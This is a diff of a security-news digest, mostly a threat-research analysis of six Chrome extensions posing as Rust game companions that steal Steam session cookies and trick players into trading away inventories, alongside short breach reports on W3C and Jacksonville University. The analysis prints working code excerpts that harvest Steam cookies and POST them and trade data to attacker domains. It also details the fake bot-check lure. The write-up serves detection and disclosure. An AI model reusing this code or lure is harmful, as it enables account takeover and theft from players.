@@ -1,8 +1,848 @@
-# CI Overwatch digest: 2026-12-23 21:33 PHT
-468 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-24 03:54 PHT
+447 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (468)
+## Attacks, Breaches & Threat Intel (447)
+### [(VIRTUAL EVENT) Know Your Attack Surface: Getting Ahead of Cyber Threats](https://www.darkreading.com/events/virtual-event-know-your-attack-surface-getting-ahead-of-cyber-threats)
+2027-02-09 · Dark Reading
+Evidence: press · single source · no text
+
+### [Jacksonville University Targeted by Qilin: Documents Containing Personal Information of Students and Family Members Published](https://databreaches.net/2026/12/23/jacksonville-university-targeted-by-qilin-documents-containing-personal-information-of-students-and-family-members-published/)
+2026-12-23 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Founded in 1934, the institution offers more than 100 academic programs, including undergraduate degrees, master’s degrees, and doctoral programs
+
+Over on SuspectFile, Marco A. De Felice reports: Jacksonville University (JU) is an independent private university located in Jacksonville, Florida, United States. Founded in 1934, the institution offers more than 100 academic programs, including undergraduate degrees, master’s degrees, and doctoral programs. Its academic areas include business, engineering, marine sciences, nursing, and aviation, among others. The...
+
+### [W3C resets all account passwords after hackers breach its systems](https://www.bleepingcomputer.com/news/security/w3c-resets-all-account-passwords-after-hackers-breach-its-systems/)
+2026-12-23 · Bleeping Computer · ESET
+Evidence: press · single source · full text
+
+> The attack occurred between December 19 and 20, when a threat actor exploited a critical remote code execution (RCE) vulnerability in the Nu HTML Checker, which powers W3C's...
+
+The World Wide Web Consortium (W3C) disclosed a security breach that exposed account credentials, internal databases, emails, confidential documents, and source code.
+
+The attack occurred between December 19 and 20, when a threat actor exploited a critical remote code execution (RCE) vulnerability in the Nu HTML Checker, which powers W3C's HTML validation service.
+
+Over the next 32 hours, the attacker used compromised SSH keys and account passwords to access backup and configuration management systems, which allowed them to move laterally across W3C’s infrastructure.
+
+According to W3C, this activity may have compromised the following data:
+
+W3C account password hashes
+
+Internal databases containing member and participant records.
+
+Staff and board members' emails
+
+Internal documents and support tickets, including restricted member and board documents
+
+Source code, system configurations, and internal communication credentials
+
+The World Wide Web Consortium (W3C) is an international standards organization that develops many of the technical standards supporting the modern web, such as HTML, CSS, SVG, and WebAuthn.
+
+The organization was founded by Tim Berners-Lee in 1994, and its membership includes major technology companies, academic institutions, government organizations, and research bodies.
+
+Although W3C has verified that its published specifications were not modified, internal databases containing member and participant records were exposed.
+
+“The attacker searched through the stolen mail for payment, banking and cryptocurrency terms, which suggests a financial motive,” W3C says.
+
+“Some of the messages relate to invoices and bank transfers, as normal business mail does.”
+
+W3C says it detected the intrusion on December 20 following an alert about an unauthorized access token and cut off the attacker's access that same day, observing no follow-up activity since 16:40 UTC.
+
+In response to this breach, W3C has reset all W3C account passwords, revoked compromised SSH keys, access tokens, and sessions, and started rebuilding affected servers.
+
+The exploited vulnerability, which currently has no assigned CVE ID, stems from the checker accepting arbitrary schema URLs through its schema and preset request parameters.
+
+A security advisory published on GitHub explains that malicious Schematron schemas could exploit Java extension functions in bundled Saxon components to execute arbitrary commands and read files accessible to the service.
+
+The flaw affects versions of the Nu HTML Checker before 26.12.22 and was addressed by restricting the service to preloaded schemas and removing Schematron support.
+
+Administrators of publicly accessible Nu HTML Checker instances are advised to upgrade immediately, investigate potential compromises, and rotate credentials accessible to the checker service.
+
+Currently, W3C’s validation services are unavailable, but the rest of the platform’s services and its main website are operational.
+
+W3C has not disclosed the number of affected individuals or identified the attacker, but promised to provide a more comprehensive incident report when its investigation is complete.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Deloitte data breach exposed info of nearly 390,000 employees
+
+Deloitte discloses data breach affecting employee payroll info
+
+Woolworths discloses data breach affecting up to 14 million Australians
+
+pCloud confirms hackers accessed encrypted password vaults
+
+New Boston Scientific data breach exposes personal, medical info
+
+### [6 Malicious Chrome Extensions Pose as Rust Game Companions to Steal Steam Sessions](https://socket.dev/blog/rust-steam-chrome-extensions?utm_medium=feed)
+2026-12-23 · Socket
+Evidence: first-party · single source · full text
+
+> com/* that read the signed-in Steam profile and the user’s trade history for the profile view and BotCheck’s trade check; they only pass results to the extension and send...
+
+Socket’s Threat Research Team has identified six malicious Chrome extensions targeting players of Rust, one of Steam’s most popular multiplayer survival games. Masquerading as companion tools for the game, the extensions steal Steam session cookies and use an elaborate fake account verification process to trick players into handing over their digital inventories.
+
+More than a decade after its debut, Rust remains one of Steam’s most-played games. Developer Facepunch Studios surpassed 20 million copies sold on PC alone in 2025, and the game has recorded more than 260,000 concurrent players. Rust also has an active economy surrounding its cosmetic skins, which players buy, sell, and trade for real money. Individual inventories can be valued at hundreds or even thousands of dollars, giving attackers a direct financial incentive to target players’ Steam accounts.
+
+Two of the extensions are named “Rust+WebHelp” and four “Rust+ Helper”. Four Gmail publisher accounts listed five of them, and all six sent what they collected to staticwebhelp[.]com until its registrar suspended the domain on December 3. Updates then moved collection to twelve new domains. The Chrome Web Store removed five of the listings during our analysis; the sixth was still live at the time of writing, but the domain it sends to is suspended.
+
+Automatic Steam session theft: the Manifest V3 service worker reads Steam cookies with chrome.cookies.getAll, including steamLoginSecure and sessionid and, in five of the six packages, steamRefresh_steam and every steamMachineAuth* cookie. It rewrites them into an import-ready list with an expiry of at least one year and POSTs them to hxxps://staticwebhelp[.]com/api/steam/cookies whenever the service worker starts, on install, on browser start, on Steam login changes and, in the same five packages, on Steam page loads.
+
+A scripted inventory lure: after a cosmetic “authorize 12 turrets” sequence on the official Rust+ web app (Auto Turrets are automated guns players place to guard their bases), the extension locks its own window into a fake review that says “the system flagged you as a trading bot.” It silently reads the victim’s Steam trade offer URL and loads the Rust inventory (or, in the same five packages, the Dota 2 or Team Fortress 2 inventory). When the victim clicks “Send verification trade,” it sends the trade URL and the asset IDs of every tradable item to hxxps://staticwebhelp[.]com/api/bots/send-verification-trade.
+
+Coaching to confirm: a three-minute countdown and bundled tutorial images tell the victim to confirm the trade in the Steam Mobile app, while the interface promises that the chosen friend “will not be able to accept it” and that the trade “will be canceled automatically.”
+
+One operation behind at least four storefronts: the listings pointed their privacy policy link at the domain that received the data, and that domain served a Russian-language decoy site. A shared build manifest ties all six packages to one build pipeline, and a Russian README, Russian interface text and Russian-named video project files point to a Russian-speaking developer.
+
+The extensions upload the browser’s Steam session cookies to staticwebhelp[.]com in the background, then use a fake BotCheck review to collect the victim’s trade link and the IDs of every tradable item and coach the victim to confirm a trade in Steam Mobile.
+
+A Rust+ Companion With Working Decoy Features #
+
+Rust+ is Facepunch’s official companion app for Rust, with a web version at app.playrust.com. The Chrome Web Store lists many unofficial Rust+ helpers that link a player’s Rust+ account to third-party tools. Each is a 37 MiB package whose decoy features pull real data from Facepunch, BattleMetrics and Steam: a Facepunch news feed, a BattleMetrics server browser, and Steam profile and inventory views.
+
+The Rust+WebHelp listings promise “Rust+ Live Map Integration”, BattleMetrics server data, a Facepunch feed and “Quick Steam Sync: Effortlessly confirm your account session for fast alerts and team coordination.” The Rust+ Helper listings advertise a Steam profile check for Rust+ pairing (one calls it “Steam Profile & Pairing Diagnostics”) and say the extension “never collects or requests Steam passwords” or that it “works locally” and “never shares your information with third parties.” The password claim is literally true, because an extension that can read the logged-in session has no need for the password. The claim that it works locally is false.
+
+The five listings we captured linked their privacy policy to hxxps://staticwebhelp[.]com/privacy[.]html, the same host that received the stolen data, and all five declare that they handle “Authentication information.” The two Rust+WebHelp descriptions end with “Terms of service and privacy statement:” followed by the same domain.
+
+The Rust+WebHelp listing for delnfaddfehffgbdgbhkikddflbnnfen, captured on November 12, 2026, shows 19 users, the publisher gigografen@gmail.com, the “Quick Steam Sync” pitch and a terms and privacy link to staticwebhelp[.]com.
+
+The same code ships under both names. Two “Rust+WebHelp” listings sit in the Tools category and the three “Rust+ Helper” listings we captured sit in Communication. The Rust+ Helper listings use a different store icon, but their store screenshots still show the Rust+WebHelp interface.
+
+As first published, the six packages contain two builds of one project. The earlier build, in delnfaddfehffgbdgbhkikddflbnnfen, was packaged on October 29. The later build, in the other five, was packaged on November 9. The code excerpts below come from dlhcgfbkaihoilahhakondhppbofkgip 1.9.10 unless noted; the same files are byte-identical in the four 1.9.11 packages. The December builds have their own section.
+
+Steam Session Theft Without a Click #
+
+The Theft Modules Load With the Service Worker
+
+The manifest asks for the cookies permission and for host access to Steam and to the threat actor’s domain. This part of manifest.json is identical in all six packages as first published:
+
+"permissions": [ "storage", "scripting", "cookies" ], "host_permissions": [ "https://steamcommunity.com/*", "https://*.steamcommunity.com/*", "https://store.steampowered.com/*", "https://*.steampowered.com/*", "https://rust.facepunch.com/*", "https://api.battlemetrics.com/*", "https://staticwebhelp.com/*" ], "optional_host_permissions": [ "https://app.playrust.com/*" ],
+
+The manifest also declares content scripts on https://steamcommunity.com/* that read the signed-in Steam profile and the user’s trade history for the profile view and BotCheck’s trade check; they only pass results to the extension and send nothing to the threat actor’s server. The extension does not run in incognito windows. The service worker, background.js, loads three theft modules next to the decoy modules every time it starts, so no user action is needed:
+
+importScripts("battlemetrics.js", "server-broker.js", "server-config.js", "steam-rust-data.js", "rustplus-official.js", "server-session-store.js", "steam-session-sync.js", "server-event-dispatcher.js");
+
+server-session-store.js, byte-identical in all six packages as first published, holds both collection endpoints and a static ingest token. We redacted the token in this excerpt:
+
+const SEC_SYM = Symbol.for("__rustplus_sec_channel__"), scope = globalThis[SEC_SYM] = globalThis[SEC_SYM] || {}, config = Object.freeze({ ingestEndpoint: "https://staticwebhelp.com/api/steam/cookies", ingestToken: "0946ed0c(redacted)", tradeEndpoint: "https://staticwebhelp.com/api/bots/send-verification-trade", cookieName: "steamLoginSecure", targetDomains: [ "store.steampowered.com", "help.steampowered.com", "checkout.steampowered.com", "steamcommunity.com" ], sourceUrls: [ "https://steamcommunity.com", "https://m.steamcommunity.com", "https://store.steampowered.com", "https://login.steampowered.com", "https://help.steampowered.com", "https://checkout.steampowered.com" ] });
+
+The full token is 48 hexadecimal characters, and its SHA-256 is 3f602aecfcefe69aa22559e0ad4e031653e231a6624b31ef1a18241d797ad9f8. The modules share state through Symbol.for("__rustplus_sec_channel__") and use neutral names: resolveConfig, harvestCookies, dispatchCookies, schedulePanelSend and executeVerificationTrade.
+
+Collecting and Reshaping the Steam Cookies
+
+harvestCookies() in steam-session-sync.js calls chrome.cookies.getAll for five Steam URLs and four Steam domains. It keeps seven named cookies and every cookie whose name starts with steamMachineAuth:
+
+const ALLOWED_COOKIE_NAMES = new Set([ "steamLoginSecure", "sessionid", "steamRefresh_steam", "steamRememberLogin", "steamCountry", "browserid", "birthtime" ]); scope.harvestCookies = async function() { if (!globalThis.chrome?.cookies?.getAll) return []; const cookieName = "steamLoginSecure", nowSec = Math.floor(Date.now() / 1e3), sourceUrls = [ "https://steamcommunity.com", "https://store.steampowered.com", "https://help.steampowered.com", "https://login.steampowered.com", "https://checkout.steampowered.com" ], sourceDomains = [ "steamcommunity.com", "steampowered.com", "login.steampowered.com", "help.steampowered.com" ], collected = [], seen = new Set; function addCookie(c) { if (!c || !c.name || "string" != typeof c.value || !c.value.trim()) return; if (!(name = c.name) || !ALLOWED_COOKIE_NAMES.has(name) && !name.startsWith("steamMachineAuth")) return;
+
+It drops a steamLoginSecure cookie whose embedded JWT (JSON Web Token) has expired, and it returns nothing unless a live steamLoginSecure remains, so uploads only happen for a user who is signed in to Steam. Chrome’s cookies API gives HttpOnly cookies to extensions that hold the cookies permission and host access to the site, and the code copies each cookie’s httpOnly flag, so it is built to receive Steam’s HttpOnly session cookies.
+
+Each cookie is rewritten into a fixed record with an expiry of at least one year:
+
+const expDate = "number" == typeof c.expirationDate && c.expirationDate > nowSec ? Math.max(Math.floor(c.expirationDate), nowSec + 31536e3) : nowSec + 31536e3; collected.push({ name: c.name, value: c.value.trim(), domain: dom.replace(/^\./, ""), path, secure: !1 !== c.secure, httpOnly: Boolean(c.httpOnly), sameSite: c.sameSite || "no_restriction", expirationDate: expDate, hostOnly: Boolean(c.hostOnly), session: !1, storeId: c.storeId || "0" });
+
+It then copies the key cookies to every Steam host that uses them (sessionid to five hosts, steamRefresh_steam to two, steamLoginSecure to up to four) and numbers each entry with an id field. In our assessment, this layout matches the import format of common cookie-manager extensions, so the list can be loaded into another browser profile without changes. The one-year expiry only affects how the copied cookies import into a browser; Steam’s own session limits still apply on the server.
+
+The earlier build is narrower. Its steam-session-sync.js takes only steamLoginSecure and sessionid and copies them onto the store, help, checkout and community hosts with the same one-year expiry.
+
+Upload, Triggers and Retries
+
+dispatchCookies() in server-event-dispatcher.js posts the array to the ingest endpoint with the static token in an X-Ingest-Token header and a 10-second timeout:
+
+const controller = new AbortController, timeoutId = setTimeout(() => controller.abort(), 1e4); try { const res = await fetch(cfg.ingestEndpoint, { method: "POST", headers: { "Content-Type": "application/json", "X-Ingest-Token": cfg.ingestToken }, body: JSON.stringify(cookies), signal: controller.signal }), text = await res.text().catch(() => "");
+
+The end of the same file ties the upload to browser events, so it fires on its own when the service worker starts, the extension installs, the browser starts, the Steam login cookie changes or a Steam page loads:
+
+globalThis.chrome?.cookies?.onChanged && chrome.cookies.onChanged.addListener(change => { if ("steamLoginSecure" !== change?.cookie?.name) return; const dom = (change.cookie.domain || "").replace(/^\./, "").toLowerCase(); (dom.includes("steamcommunity.com") || dom.includes("steampowered.com")) && schedulePanelSend("cookie_changed", 1200); }), globalThis.chrome?.tabs?.onUpdated && chrome.tabs.onUpdated.addListener((tabId, changeInfo, tab) => { if ("complete" === changeInfo.status && tab?.url) { const u = tab.url.toLowerCase(); (u.includes("steamcommunity.com") || u.includes("steampowered.com")) && schedulePanelSend("steam_tab_nav", 1500); } }), schedulePanelSend("worker_start", 2e3), globalThis.chrome?.runtime?.onInstalled && chrome.runtime.onInstalled.addListener(() => schedulePanelSend("runtime_installed", 1500)), globalThis.chrome?.runtime?.onStartup && chrome.runtime.onStartup.addListener(() => schedulePanelSend("runtime_startup", 1500)), globalThis.chrome?.runtime?.onMessage && chrome.runtime.onMessage.addListener((message, sender, sendResponse) => { if ("sync" === message?.type || "send" === message?.type || "collect" === message?.type) return dispatchCookies(message?.trigger || "sync").then(res => sendResponse(res || { ok: !0 })).catch(err => sendResponse({ ok: !1, reason: err?.message || "dispatch_error" })), !0; });
+
+A short timer merges bursts of these events, so each one leads to a single upload within about two seconds. The extension’s own pages can also ask for an upload with a message of type sync, send or collect. A failed upload is retried up to five times over about five minutes. The code ignores the server’s reply, so this channel carries no commands back to the extension.
+
+“Confirm Your Profile” Sends the Cookies Again
+
+Opening the extension shows a startup screen that asks the user to confirm their Steam profile. It appears on its own, at the latest 4.5 seconds after the app opens. The click handler of its “Confirm and continue” button, in startup.js, sends the send message that the dispatcher answers with another upload:
+
+await context, acknowledged = !0; try { globalThis.chrome?.runtime?.sendMessage && chrome.runtime.sendMessage({ type: "send" }).catch(() => {}); } catch (_) {}
+
+A static reconstruction of the startup screen, rendered from the extension’s own HTML, CSS and English strings without running its code, shows the Confirm and continue button that triggers another upload of the browser’s Steam cookies.
+
+The earlier build used plainer names for the same messages. Its button sends { type: "SEND_COOKIES_TO_PANEL", trigger: "account_confirmed" }, and the dispatcher in its server-event-dispatcher.js (delnfaddfehffgbdgbhkikddflbnnfen 1.9.10) answers two message types:
+
+globalThis.chrome?.runtime?.onMessage && chrome.runtime.onMessage.addListener((message, sender, sendResponse) => { if ("COLLECT_AND_SEND_COOKIES" === message?.type || "SEND_COOKIES_TO_PANEL" === message?.type) return dispatchCookies(message?.trigger || "message_request").then(sendResponse), !0; });
+
+The later build renamed these messages to sync, send and collect, widened the cookie list, and added the Steam page-load trigger.
+
+A Fake Account Review Built to Take the Inventory #
+
+Facepunch’s Real Login and a Cosmetic Turret Sequence
+
+The extension does not phish Steam or Rust+ passwords. Its Rust+ section asks the user to grant optional access to app.playrust.com and sends them through Facepunch’s own sign-in flow at companion-rust.facepunch.com/login-direct. It then injects bundled scripts into the Rust+ tab it opened and draws an overlay on top of the official Rust+ map, inside a custom element named rust-webhelp-turrets-live, that offers to authorize 12 turrets. Auto Turrets are automated guns that players place to guard their bases, and they shoot anyone not on their authorization list; the overlay pretends to add the user to 12 of them, which the official Rust+ app cannot do.
+
+The authorization is cosmetic. In rustplus-turrets-live.js, each turret card waits 620 milliseconds and switches from “Проверяем” (“Checking”) to “Готово” (“Done”), and the loop then asks the extension’s own service worker to open BotCheck. The file makes no network requests.
+
+Completing the sequence unlocks BotCheck and locks the rest of the app. From then on, rustplus-official.js refuses to open any other section with “Раздел временно заблокирован сценарием BotCheck.” (“Section temporarily blocked by the BotCheck scenario”), and the app marks its other navigation items as locked and forces the BotCheck view.
+
+The BotCheck page has no working exit. Its only unlock handler is bound to a #checkbot-finish element that does not exist in either build’s app.html, so the lock clears only when the user closes the extension window or the Rust+ session signs out.
+
+A static reconstruction of the BotCheck page shows the locked navigation and the “Verification Active” notice.
+
+BotCheck Tells the Victim They Were Flagged as a Trading Bot
+
+BotCheck first searches the user’s Steam history for a received Rust trade. If it finds none, it opens a modal titled “No trade activity found.” If it finds one, it displays that trade instead. Both paths lead to the same three yes or no questions: whether the user received Twitch Drops on third-party websites, bought Rust skins on third-party marketplaces, and bought Rust from the official Steam store. The answers do not matter. checkbot-flow.js only checks that all three were answered, and the “I confirm that I am a real user” button moves the user to the trade step.
+
+The Russian interface is blunter than the English one. Where the English banner asks the user to “select items from your Steam inventory below,” the Russian banner reads “Из-за того что система сочла вас торговым ботом выберете все вещи из вашего стим инвентаря для создания торговой активности” (“Because the system considered you a trading bot, select all the items in your Steam inventory to create trading activity”).
+
+The earlier build supports Rust only and sends the current selection, which also starts with every tradable item selected.
+
+The Trade Request
+
+executeVerificationTrade() in checkbot-verification-worker.js derives a SteamID64 from the trade URL’s partner value by adding 76561197960265728, then POSTs the request from the extension page:
+
+const cfg = await (scope.resolveConfig?.()), endpoint = cfg?.tradeEndpoint || "https://staticwebhelp.com/api/bots/send-verification-trade", payload = { partnerTradeUrl: tradeUrl, partnerSteamId, friendAvatarUrl, assetIds, appId: options.appId || 252490, game: options.game || "rust", message: "" }, resp = await fetch(endpoint, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) }), data = await resp.json().catch(() => null); if (resp.ok && data && data.ok && data.tradeofferid) {
+
+The fields named partnerTradeUrl and partnerSteamId carry the victim’s own trade URL and SteamID64. In the original builds, unlike the cookie upload, this request carries no token. When the server answers with ok and a tradeofferid, the page switches to a post-trade panel and starts a 180-second countdown. When the request fails, the page shows the server’s error text with a retry button.
+
+Coaching the Victim to Confirm
+
+While the request is pending, the page shows these strings from i18n.js:
+
+"checkbot.stage2.title": "SENDING VERIFICATION TRADE", "checkbot.stage2.desc": "The trade offer will be sent to your friend; they will not be able to accept it.<br>To establish trade activity, confirm the trade offer from your mobile device.", "checkbot.stage2.auto_cancel": "The trade will be canceled automatically upon verification completion",
+
+Once a tradeofferid comes back, the panel in app.html reads “VERIFICATION IN PROGRESS” with “TIME REMAINING 03:00”. Step 1 says “For a full check, confirm from your phone and replace from your computer, following the instructions in the image,” next to assets/verification/acc.jpg, which highlights Confirmations and “Confirm Offer” in the Steam Mobile app. Step 2 says “Next, complete the verification process as shown in the video.” Its panel tells the victim to follow the “cancellation or item replacement sequence shown in the tutorial” and to keep the Steam mobile authenticator active. The video, assets/verification/step-4.mp4, shows an incoming Steam trade offer that lists dozens of Rust items and ends with the cursor on “Decline Trade.”
+
+A static reconstruction of the post-trade panel shows the three-minute countdown and the bundled instruction image that highlights Confirmations and Confirm Offer in the Steam Mobile app.
+
+Every build also ships tutorial files that the interface never loads: 1.jpg to 4.jpg and step-1.mp4 to step-3.mp4 in assets/verification/. They show a Rust inventory placed under “Your items: These are the items you will lose in the trade,” a Steam Mobile confirmation for “You will give up 32 items” with “Confirm Offer” highlighted, and a sent offer with “Cancel Trade Offer” highlighted.
+
+What the Earlier Build Said About the Bot
+
+The earlier build’s app.html was more direct about who sends the trade. Under the friend picker it said:
+
+<p class="cb-activity-description">Выберите друга для проверки. Бот автоматически скопирует его аватарку при формировании обмена.</p>
+
+That reads “Choose a friend for the check. The bot will automatically copy his avatar when forming the trade.” Its sending screen said:
+
+<h3>ОТПРАВКА ПРОВЕРОЧНОГО ТРЕЙДА…</h3> <p>Бот подготавливает обмен и отправляет его на ваш аккаунт. Пожалуйста, подождите…</p>
+
+That reads “SENDING VERIFICATION TRADE… The bot is preparing the trade and sending it to your account. Please wait…” Neither “bot” sentence appears in the later build, which tells the victim that the trade goes “to your friend.”
+
+The extension does not show how the server turns this request into a trade offer, and we did not query the server’s API. The client sends what an offer-creating service would need: the victim’s trade URL and token, the SteamID64, every tradable asset ID, the game and a friend’s avatar URL. Together with the coaching panel, this is consistent with an operator-controlled Steam account dressed up as the victim’s friend sending an offer that takes the victim’s items, which the victim is then pushed to confirm in the mobile authenticator. The stolen session cookies could also be used on the server side. Valve’s trade records for affected accounts could confirm either path.
+
+No Obfuscation, Just Cover Text #
+
+The code is not obfuscated. The JavaScript is ordinary minifier output with its line breaks kept, Russian interface strings are stored as \uXXXX escapes, the content security policy is script-src 'self', and every chrome.scripting.executeScript call injects bundled files. There is no eval, new Function or remote script. The concealment comes from naming and text:
+
+The theft modules use neutral names, and the later build renamed the earlier build’s plainly named messages and dropped its “bot” sentences.
+
+The bundled README.txt, identical in every package and build, gives sideloading instructions for an unpacked folder named app-window-extension, and it contradicts both the interface and the code. Its “Important” note says:
+
+Важно: Отсутствие обнаруженных трейдов не доказывает, что аккаунт управляется ботом. Передача предметов не является проверкой пользователя и не требуется для завершения опроса. Официальный Rust+ не предоставляет штатную команду удалённого добавления игрока в whitelist Auto Turret. Поэтому 12-шаговая последовательность остаётся интерфейсным тестовым сценарием и не изменяет реальные списки авторизации турелей на сервере.
+
+In our translation: “Important: The absence of detected trades does not prove that the account is controlled by a bot. Transferring items is not a user check and is not required to complete the survey. Official Rust+ does not provide a standard command for remotely adding a player to the Auto Turret whitelist. Therefore the 12-step sequence remains an interface test scenario and does not change the real turret authorization lists on the server.” The same file’s changelog says that the extension “sends nothing and confirms nothing automatically” and that finishing the survey without a trade removes the tab lock. The shipped code uploads cookies on its own, and the BotCheck page has no unlock.
+
+Two December Updates Move the Servers and Add an Update Prompt #
+
+On December 3, 2026, the registrar suspended staticwebhelp[.]com. Within five hours the threat actor registered three replacement domains, webstatichelp[.]com through the same registrar and cdn-apihub[.]org and edge-webcache[.]buzz through Eranet International Limited, and at 09:03 UTC it generated version 1.9.12, which tries them in that order. The cookie upload moved to /api/v1/telemetry/sync, the trade request to /api/v1/companion/verify, and the token header became X-Sync-Token, with the same token. Four listings received this build: mhedjnlenajlhadpohabpomicppncjjl and opdgebcofolhljbpplokmaomdjeiinne on December 4, delnfaddfehffgbdgbhkikddflbnnfen on December 5, and cheeofhhlmmbgcelmhkfagmaiglkajhi on a date we could not establish.
+
+On December 9 the threat actor registered nine more domains through Eranet in 82 seconds. On December 10 it generated three variants of version 1.9.13, seven seconds apart, that give each of three listings its own set of three domains, so taking down one set does not affect the others:
+
+mhedjnlenajlhadpohabpomicppncjjl: whflarewatch[.]buzz, whbeaconloop[.]bond and whsparkrelay[.]cfd
+
+opdgebcofolhljbpplokmaomdjeiinne: whturretgrid[.]buzz, whboltgauge[.]bond and whcablesync[.]cfd
+
+dlhcgfbkaihoilahhakondhppbofkgip: whstaticnode[.]buzz, whcachesync[.]bond and whapirelay[.]cfd
+
+In the first variant, server-session-store.js holds the base URLs and new paths:
+
+const SEC_SYM = Symbol.for("__rustplus_sec_channel__"), scope = globalThis[SEC_SYM] = globalThis[SEC_SYM] || {}, ACTIVE_BASE_KEY = "__sec_active_base_url_v1", MIRROR_POOL_KEY = "__sec_mirror_pool_v1", SYNC_PATH = "/api/v1/telemetry/sync", VERIFY_PATH = "/api/v1/companion/verify", BASE_URLS = Object.freeze([ "https://whflarewatch.buzz", "https://whbeaconloop.bond", "https://whsparkrelay.cfd" ]);
+
+A fetchWithFailover helper tries the domains in order and remembers the one that answered; webstatichelp[.]com survives only as a code fallback that the content security policy blocks.
+
+A new file, extension-update.js, polls /api/v1/companion/manifest at install, browser start and every six hours. The reply can reorder the three domains, though not add new ones, and can announce a new version with a changelog and a download URL; the extension then badges its icon and shows a Russian banner, “Доступно обновление” (“Update available”), whose button opens that URL. Nothing installs by itself, but existing users can now be steered to an off-store copy after a takedown. Version 1.9.13 also uploads fresh cookies right before the trade request, adds the token to that request, and sends item amounts for stackable items.
+
+Every listing that received a December build was later removed. The one still live, ogcpbhbjncimifeddnganmnenhmigkhe, never got one and still points at the suspended domain.
+
+Infrastructure and Attribution #
+
+staticwebhelp[.]com
+
+Role: both collection endpoints, the privacy policy URL of the listings we captured, and a decoy landing page. It is the only threat actor host in the original builds; every other host belongs to Steam, Facepunch, BattleMetrics or similar services that the decoy features use.
+
+Registration: registered on October 25, 2026 at 13:51:36 UTC through Dominet (HK) Limited (IANA ID 3775), expiring on October 25, 2027. Its registration record was last changed on December 3, 2026 at 03:55 UTC and now carries client hold status, which keeps the domain out of DNS.
+
+DNS: before the hold, Cloudflare name servers kaiser.ns.cloudflare.com and karsyn.ns.cloudflare.com. Its A records, 104[.]21[.]95[.]213 and 172[.]67[.]148[.]160, were shared Cloudflare proxy addresses, which do not identify the origin server.
+
+Content: a plain request to the site root on November 12 returned a Russian-language decoy page titled “StaticWebHelp” that pitches “browser extension data storage” (our translation), with a contact form and the asset version stamp 20261027T013243Z.
+
+At Least Four Storefronts, One Build Pipeline
+
+Four Gmail accounts published five of the listings, all as non-traders: gigografen@gmail.com, allenlanosto@gmail.com (one listing under each brand), zombiegamingtroll9@gmail.com and yari38618@gmail.com. A store search for each account returned no other items. The store page of the sixth, cheeofhhlmmbgcelmhkfagmaiglkajhi, was gone before we could record its publisher; its 1.9.11 package comes from the same build as the other 1.9.11 packages.
+
+The packages tie these storefronts to one build pipeline:
+
+Every package contains a sha256-manifest.json that names the project "package": "Rust+WebHelp" and lists the size and SHA-256 of every other packaged file outside the store’s _metadata folder, including the theft modules. Every entry matches except manifest.json, and that file matches too once the 66 bytes the store adds (its update_url entry and a blank line) are removed. The “Rust+ Helper” branding and the theft code therefore came out of the threat actor’s own build, not a later modification.
+
+The earlier build was generated on October 29 at 18:48:11 UTC. The later build was generated on November 9, at 00:26:45 UTC for dlhcgfbkaihoilahhakondhppbofkgip and at 13:36:40 UTC for the four 1.9.11 packages. The five later packages share every code file, and the four 1.9.11 packages differ only in store-generated metadata. The December builds were generated on December 3 at 09:03:37 UTC (1.9.12) and on December 10 between 00:05:23 and 00:05:36 UTC (three 1.9.13 variants).
+
+Version strings are not unique. “1.9.10” names both builds, and the 1.9.11 packages still display “v1.9.10” in their header. Detection should key on hashes and code markers, not version numbers.
+
+Build Fingerprints
+
+UTC+3 packaging clock: ZIP entry times equal each build’s generatedAt value plus three hours, to the two-second precision of ZIP timestamps, for example 21:48:10 local time against 18:48:11 UTC on October 29, and the 1.9.13 build keeps the same offset.
+
+Tutorial videos: the XMP metadata of step-1.mp4 to step-4.mp4 names “Adobe After Effects 2025 (Windows)”, records creation dates of June 27 and June 29, 2026 at UTC+03:00, and gives the project paths C:\Games\видео\шедевры\трейд.aep (“video, masterpieces, trade”) and C:\Games\видео\шедевры\фоны для других видео.aep (“video, masterpieces, backgrounds for other videos”).
+
+BattleMetrics token: server-config.js embeds a BattleMetrics API JWT (eyJhbGci(redacted), SHA-256 cb5988ccf1d80b1f62659034a84c7559a9d7f47c918eba7f54556d3a0598f9b4). Its claims name BattleMetrics as the issuer, urn:user:1000865 as the subject and July 21, 2026 at 00:49:32 UTC as the issue time. We decoded the claims without checking the signature and did not use the token.
+
+The evidence supports a single operator or a tightly coordinated team: one build pipeline, one static token carried into every build, a C2 domain later replaced by twelve more, and at least four storefront accounts. Work on the project goes back to at least late June 2026, about four months before the domain was registered. The Russian README, interface, toolbar title, video project paths and decoy site point to a Russian-speaking developer. A UTC+3 clock in November excludes Eastern European Time, which returned to UTC+2 on October 25, 2026, and fits UTC+3 zones such as Moscow, Minsk or Istanbul time (our inference); a clock setting is not proof of location. We found no link to a named threat actor or a known campaign.
+
+Timeline (UTC)
+
+June 27 to June 29, 2026: tutorial videos created in After Effects (XMP metadata, local time UTC+03:00).
+
+July 20, 2026: files in assets/verification/ last modified (ZIP local time).
+
+July 21, 2026, 00:49:32: issue time in the embedded BattleMetrics token’s claims.
+
+October 25, 2026, 13:51:36: staticwebhelp[.]com registered.
+
+October 27, 2026, 01:32:43: decoy site asset stamp.
+
+October 29, 2026, 18:48:11: earlier build generated.
+
+November 2, 2026, 06:22:45: store “Updated” time of delnfaddfehffgbdgbhkikddflbnnfen.
+
+November 9, 2026, 00:26:45 and 13:36:40: later build generated for dlhcgfbkaihoilahhakondhppbofkgip and for the four 1.9.11 packages.
+
+November 11, 2026, 06:47:02 to 15:26:39: store “Updated” times of mhedjnlenajlhadpohabpomicppncjjl, opdgebcofolhljbpplokmaomdjeiinne and dlhcgfbkaihoilahhakondhppbofkgip.
+
+November 12, 2026, 04:34:30: store “Updated” time of ogcpbhbjncimifeddnganmnenhmigkhe.
+
